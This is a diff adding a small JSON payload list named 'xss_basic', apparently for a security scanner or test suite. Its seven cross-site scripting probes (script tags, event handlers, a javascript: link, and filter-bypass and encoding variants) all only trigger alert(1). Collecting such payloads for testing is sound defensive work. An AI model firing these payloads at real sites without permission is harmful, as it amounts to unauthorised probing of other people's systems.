@@ -1,0 +1,13 @@
+{
+  "name": "xss_basic",
+  "category": "xss",
+  "items": [
+    { "label": "script_alert", "value": "<script>alert(1)</script>", "tags": ["baseline", "html_context"] },
+    { "label": "img_onerror", "value": "<img src=x onerror=alert(1)>", "tags": ["attr_context"] },
+    { "label": "svg_onload", "value": "<svg onload=alert(1)>", "tags": ["html_context"] },
+    { "label": "href_js", "value": "<a href=\"javascript:alert(1)\">x</a>", "tags": ["attr_uri"] },
+    { "label": "broken_tag_script", "value": "<scr<script>ipt>alert(1)</scr</script>ipt>", "tags": ["filter_bypass"] },
+    { "label": "unicode_in_js", "value": "<img src=x onerror=al\\u0065rt(1)>", "tags": ["js_context", "unicode_literal"] },
+    { "label": "html_entity_img", "value": "&lt;img src=x onerror=alert(1)&gt;", "tags": ["html_entities"] }
+  ]
+}
